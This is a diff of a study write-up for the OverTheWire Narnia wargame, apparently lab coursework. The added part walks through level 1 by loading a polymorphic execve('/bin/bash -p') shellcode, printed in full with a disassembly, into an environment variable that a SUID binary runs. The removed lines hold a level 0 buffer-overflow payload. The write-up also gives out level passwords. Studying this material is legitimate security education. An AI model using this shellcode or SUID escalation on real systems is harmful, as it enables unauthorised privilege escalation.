@@ -4,114 +4,342 @@ In this [lab](https://labs-96bb6e.pages.gitlab.kuleuven.be/lab_memsafety/narnia0
 
 
 ```bash
-~ $ssh narnia0@narnia.labs.overthewire.org -p 2226
+$ ssh narnia1@narnia.labs.overthewire.org -p 2226
                                                 _       
                          _ __   __ _ _ __ _ __ (_) __ _ 
                         | '_ \ / _` | '__| '_ \| |/ _` |
                         | | | | (_| | |  | | | | | (_| |
                         |_| |_|\__,_|_|  |_| |_|_|\__,_|
-
+                                                        
 
                       This is an OverTheWire game server. 
             More information on http://www.overthewire.org/wargames
 
 backend: gibson-1
-narnia0@narnia.labs.overthewire.org's password: 
+narnia1@narnia.labs.overthewire.org's password: 
+
 ```
 
 
 
 ## Summary
 
-1. SSH Connection & System Reconnaissance
-- Connected to narnia.labs.overthewire.org:2226 as narnia0/narnia0
-- Explored the system: whoami, cat /etc/os-release, lscpu
-- Found the password directory: /etc/narnia_pass/ containing passwords for narnia0–narnia9
-- Discovered you can only read your own password (narnia0) due to file permissions (-r--------)
-
-2. Discovered the SUID Binary
-- Found /narnia/narnia0 — a SUID binary owned by narnia1 with group narnia0
-- Permissions: -r-sr-x--- → the s in owner position = SUID bit set
-- This means when you (narnia0, as group member) execute it, it runs as narnia1
-
-3. Analyzed the Vulnerable C Code (/narnia/narnia0.c)
-- buffer overflow
-
-4. Exploited the Buffer Overflow
-- Crafted payload: 20 bytes filler + 0xdeadbeef in little-endian (\xef\xbe\xad\xde)
-- Used: (echo -e 'xxxxxxxxxxxxxxxxxxxx\xef\xbe\xad\xde'; cat) | ./narnia0
-- Triggered setreuid(geteuid(), geteuid()) → system("/bin/sh") → root shell as narnia1
-
-
-5. Retrieved the Next Password
-```bash
-Run
-whoami        # → narnia1
-cat /etc/narnia_pass/narnia1   # → O8dJypubLr
-```
-
-
-6. Rust Comparison
-- Created a Rust project (rust-narnia) that mimics the logic
-- Demonstrated why Rust prevents this: String is heap-allocated, growable, bounds-checked — no adjacent stack variable to corrupt
-
-
-
-
-
-
-
-
-
-
-
-
 
 
 
 ## LEt's get started
 
-
+### Login
 SSH Information
 ```bash
 Host: narnia.labs.overthewire.org
 Port: 2226
-Username: narnia0
-Password: narnia0
+Username: narnia1
+Password: O8dJypubLr
 ```
 
-In this lab we will learn how to login to a Linux machine. We guide you through the login process and get to know the system. Try to run the commands without looking at the results yet, check the hints if you are stuck. From the next lab onwards we will provide less hints.
 
-### Login
-Open a terminal (or use your favorite SSH client) and login via SSH using the information above.
-You should receive a message similar to the following:
+## 1. The sourcecode
+Immediately go and have a look at the sourcecode for narnia1.
+```bash
+cd /narnia
+cat narnia1.c
+```
+
+Main idea :
+- This exploit worked ONLY when memory was executable
+- Mimics the `passwd` binary with owner narnia2 (root). But narnia1 (user) needs to be able to run it to change its own password. 
+- Artificially narnia1 is the owner of the .c code, usually attackers need to reverse engineer the binaries to find exploits.
+
+Flow !
+- Attacker stores escalation-of-privilege code as string inside ENV.
+- run a SUID binary as another user 
+- the binary now runs the shellcode inside the env we put earlier
+- we have opened a shell with full privileges as another user.
+
+```c
+#include <stdio.h>
+
+int main(){
+    // 1. Declare `ret` as a function pointer (uninitialized — just an 8-byte slot on stack)
+    int (*ret)();
+
+    // 2. Check if the EGG environment variable is unset in THIS process
+    if(getenv("EGG")==NULL){
+        // 3. If unset, print message and exit (handled above)
+        printf("Give me something to execute at the env-variable EGG\n");
+        exit(1);
+    }
+
+    // 4. Point the function pointer to the ADDRESS of EGG's value in env segment
+    printf("Trying to execute EGG!\n");
+    ret = getenv("EGG");
+
+    // If EGG contains shellcode → spawns shell WITH THIS BINARY'S PRIVILEGES (narnia2)
+    ret();
+
+    return 0;
+}
+```
+Unfinished function :
+1. Declare `ret` as a function pointer thats uninitilaized (simple slot to hold an address).
+2. Check if the EGG environement variable is unset.
+3. If unset, prints to the user the status.
+4. `getenv("EGG")` reads attacker-controller data from env segment.
+4. Points the emtpy function pointer to the EGG address.
+5. `ret()` now executes the data within `EGG` as code with SUID privileges (narnia2).
+
+
+Vulnerability :
+- `getenv()` returns `* char`, but then its assigned to a function pointer.
+- this is a type mismatch in C.
+
 
 ```bash
-~ $ssh narnia0@narnia.labs.overthewire.org -p 2226
-                                                _       
-                         _ __   __ _ _ __ _ __ (_) __ _ 
-                        | '_ \ / _` | '__| '_ \| |/ _` |
-                        | | | | (_| | |  | | | | | (_| |
-                        |_| |_|\__,_|_|  |_| |_|_|\__,_|
+$ ls -la /narnia/
+-r-sr-x---  1 narnia2 narnia1 14880 Oct 25 13:39 narnia1
+-r--r-----  1 narnia1 narnia1  1053 Oct 25 13:39 narnia1.c
+```
+--> note that the binary is owned by narnia2, and group narnia1.
+--> AND the SUID bit `s` is set, this means the group can run as the owner.
+
+### Env variables
+Env vars are Key-value strings stored in every process's memory by the kernel. Used for configuration, paths, user info, etc.
+- They live outside the stack and heap.
+- **Inherited** by child processes (including SUID binaries)
+- **Writable** by any process (`export`, `putenv`, `setenv`)
+
+```bash
+export EGG='Hello World!'   # Set in current shell (no privileges needed)
+echo $EGG                   # Read value
+env                         # List all env vars
+env | grep EGG              # Filter
+unset EGG                   # Remove
+```
+-> what if we put malicious code as data string in it ? And try to execute it ?
 
 
-                      This is an OverTheWire game server. 
-            More information on http://www.overthewire.org/wargames
+### Attack flow :
+1. Log in as narnia1 (just logged in with password).
+2. Attacker (with no priviliges) sets an env var that holds data strings containing code to spawn a shell.
+    - No special priv - any user can do it.
+    - Shellcode lives in narnia1's env segment ! 
+2. Attacker runs the SUID binary as narnia2
 
-backend: gibson-1
-narnia0@narnia.labs.overthewire.org's password: 
+
+### Modern protections
+This only worked between 1995-2005 when data was executable (NX/DEP) and no ASLR, today :
+- NX / DEP: memory may be non-executable.
+- ASLR: addresses are randomized.
+- Stack canaries: detect stack overwrites.
+- PIE: binary loaded at randomized base.
+- RELRO: protects relocation/GOT data.
+
+
+
+
+### Create the Exploit
+First we need to set the EGG env variable to be the exact bytes :
+```bash
+# Won't work, the shell will store the literal characters : \  x  e  b  \  x  1  1  \  x  5  e
+export EGG='\xeb\x11\x5e'
+```
+-> so we can't just type them, we need to write a small helper program :
+1. Write a small program that outputs the exact bytes we need to stdout
+2. set its output to EGG by running it (pipe).
+-> we do this in the `/tmp` folder, `/narnia` is read-only !
+
+
+```bash
+# Create a temporary file
+mktemp
+
+# example output : /tmp/tmp.TDtqOY8c1c
+
+# make it a .c
+mv /tmp/tmp.TDtqOY8c1c /tmp/tmp.TDtqOY8c1c.c
+
+# put in the shellcode - see later
+nano /tmp/tmp.TDtqOY8c1c.c
+
+# compile it into a binary
+gcc /tmp/tmp.TDtqOY8c1c.c -o /tmp/tmp.TDtqOY8c1c
+
+
+# fill the env var with the helpers output
+export EGG=`/tmp/tmp.TDtqOY8c1c`
+
+
+# 
+narnia1@narnia:/tmp$ /narnia/narnia1
+Trying to execute EGG!
+bash-5.3$ whoami
+narnia2
+bash-5.3$ cat /etc/narnia_pass/narnia2
+0h8Tj5fxbv
+
 ```
 
-Next you see a message that the server is running a game called "Narnia" and some information about the server. Scroll up and read the information.
-You should see the prompt:
-
-> narnia0@narnia:~$ 
-Now you are logged in. Let's start hacking!
 
 
 
 
 
+### The shellcode
+Get the shellcode from https://shell-storm.org/shellcode/files/shellcode-607.html (website full of hacks)
+```c
+/*
+
+Title: 	Linux x86 - polymorphic execve("/bin/bash", ["/bin/bash", "-p"], NULL) - 57 bytes
+Author:	Jonathan Salwan
+Mail:	submit@shell-storm.org
+Web:	http://www.shell-storm.org
+
+!Database of Shellcodes http://www.shell-storm.org/shellcode/
+
+
+sh sets (euid, egid) to (uid, gid) if -p not supplied and uid < 100
+Read more: http://www.faqs.org/faqs/unix-faq/shell/bash/#ixzz0mzPmJC49
+
+Based on http://www.shell-storm.org/shellcode/files/shellcode-606.php
+*/
+
+#include <stdio.h>
+
+char shellcode[] = "\xeb\x11\x5e\x31\xc9\xb1\x21\x80"
+		   "\x6c\x0e\xff\x01\x80\xe9\x01\x75"
+  		   "\xf6\xeb\x05\xe8\xea\xff\xff\xff"
+		   "\x6b\x0c\x59\x9a\x53\x67\x69\x2e"
+		   "\x71\x8a\xe2\x53\x6b\x69\x69\x30"
+		   "\x63\x62\x74\x69\x30\x63\x6a\x6f"
+		   "\x8a\xe4\x53\x52\x54\x8a\xe2\xce"
+		   "\x81";
+
+int main(int argc, char *argv[])
+{
+       	fprintf(stdout,"Length: %d\n",strlen(shellcode));
+	(*(void(*)()) shellcode)();       
+}
+```
+Understanding the shell code is useful for understanding why this works but not required for the exam.
+In short:
+- The payload (= the code we want to inject) writes NUL (0x00) bytes into memory when executed (see below), which are C string terminators.
+- Any 0x00 in the payload would truncate it (C stops at 0x00 with reading a string), so we needed to encode it, in this case we added +1 to every of the 33 bytes, in this way we 'encrypt' our malicious code.
+
+
+So decoding the payload requires to subtract 1 from every value of the 33 bytes (=size of the payload).
+That's exactly what this code does:
+```c
+eb 11              jmp short +0x11
+                   ; jump forward 17 bytes to the call instruction; part of the jmp/call/pop position-independent trick
+
+5e                 pop esi
+                   ; ESI <- address of encoded data (pop return address pushed by call)
+
+31 c9              xor ecx, ecx
+                   ; ECX = 0
+
+b1 21              mov cl, 0x21
+                   ; CL = 33: number of bytes to decode
+
+80 6c 0e ff 01     sub byte ptr [esi + ecx - 1], 0x01
+                   ; decode step: subtract 1 from byte at [ESI + CL - 1]
+
+80 e9 01           sub cl, 0x01
+                   ; decrement CL (part of the loop control)
+
+75 f6              jne back-to-decode
+                   ; loop while CL != 0
+
+eb 05              jmp short +0x5
+                   ; continue jmp/call/pop sequence, jump over the next call instruction to our now decoded payload
+
+e8 ea ff ff ff     call  (back to pop target, this is a rel32 call to -22 bytes, 0xFFFFFFEA = -22)
+                   ; pushes address of encoded-data onto stack (so pop esi gets it)
+
+6b 0c 59 9a 53 67  ; (start of 33 encoded bytes, the ENCODED PAYLOAD)
+69 2e 71 8a e2 53
+6b 69 69 30 63 62
+74 69 30 63 6a 6f
+8a e4 53 52 54 8a
+e2 ce 81
+                   ; 33 bytes of encoded data (each byte has been incremented by 1).
+                   ; After the decoder loop runs, each of these bytes becomes (byte - 1)
+                   ; and form the actual executable payload.
+```
+
+
+
+
+### Decoded payload
+This is the code that gets executed in the end, it does a system call using execve and calls /bin/bash -p
+-p makes sure permissions get transferred, so we run the bash as narnia2 (remember the 's' permission for setuid).
+
+You first see the code building the -p argument in ecx and the /bin/bash in ebx
+Next it pushes both on the stack and points esp to ecx, which is the beginning of this newly created array ["/bin/bash","-p",NULL].
+The last command executes the syscall.
+```c
+6a 0b              push 0x0b
+                   ; push syscall number 11 (execve)
+
+58                 pop eax
+                   ; eax = 11 (sys_execve)
+
+99                 cdq
+                   ; edx = 0
+
+52                 push edx
+                   ; push NULL (string/argv terminator)
+
+66 68 2d 70        pushw 0x702d
+                   ; push "-p" (little-endian two-byte push)
+
+89 e1              mov ecx, esp
+                   ; ecx -> pointer to "-p"
+
+52                 push edx
+                   ; push NULL (end of pointer list)
+
+6a 68              push 0x68
+                   ; part of building "/bash" on the stack, this is the "h", but padded with 3 NULs 0x00
+
+68 2f 62 61 73     push 0x7361622f
+                   ; push "/bas"
+
+68 2f 62 69 6e     push 0x6e69622f
+                   ; push "/bin"
+
+89 e3              mov ebx, esp
+                   ; ebx -> pointer to "/bin/bash" (filename)
+
+52                 push edx
+                   ; push NULL (argv terminator)
+
+51                 push ecx
+                   ; push pointer to "-p"
+
+53                 push ebx
+                   ; push pointer to "/bin/bash"
+
+89 e1              mov ecx, esp
+                   ; ecx -> argv array pointer (["/bin/bash","-p",NULL])
+
+cd 80              int 0x80
+                   ; syscall: execve(ebx, ecx, edx) => execve("/bin/bash", argv, NULL)
+```
+
+
+
+
+
+
+
+
+
+
+
+
+---
 ## 1. Get to know the system
 Let us start by getting to know the system in which we are working.
 
